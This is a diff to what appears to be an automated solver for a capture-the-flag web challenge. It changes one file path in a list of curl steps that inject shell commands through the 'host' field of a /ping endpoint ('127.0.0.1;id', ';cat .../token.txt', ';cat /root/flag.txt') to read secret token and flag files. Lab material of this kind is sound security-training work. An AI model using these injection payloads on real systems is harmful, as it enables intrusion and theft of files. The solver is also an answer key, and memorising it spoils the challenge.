@@ -22,7 +22,7 @@ solver:
     command: curl -s -X POST http://{target.webapp}/ping -d 'host=127.0.0.1;id' | grep -c uid
     expect: '1'
   - name: Extract token 1 via command injection
-    command: curl -s -X POST http://{target.webapp}/ping -d 'host=127.0.0.1;cat /opt/cloudping/config/token.txt' | grep -E '^[a-z0-9_]+$' | head -1
+    command: curl -s -X POST http://{target.webapp}/ping -d 'host=127.0.0.1;cat /opt/trailline/config/token.txt' | grep -E '^[a-z0-9_]+$' | head -1
     expect: cmd
   - name: Extract token 2 via command injection
     command: curl -s -X POST http://{target.webapp}/ping -d 'host=127.0.0.1;cat /root/flag.txt' | grep -E '^[a-z0-9_]+$' | head -1
